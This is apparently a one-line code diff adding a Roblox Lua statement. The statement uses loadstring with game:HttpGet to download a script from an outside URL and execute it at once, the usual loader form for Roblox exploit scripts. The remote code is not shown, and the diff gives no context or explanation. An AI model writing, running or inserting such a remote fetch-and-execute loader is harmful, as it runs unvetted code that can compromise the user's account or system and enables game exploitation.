@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://asia-epex-version1.ai.studio/raw/epex-26e39314"))()
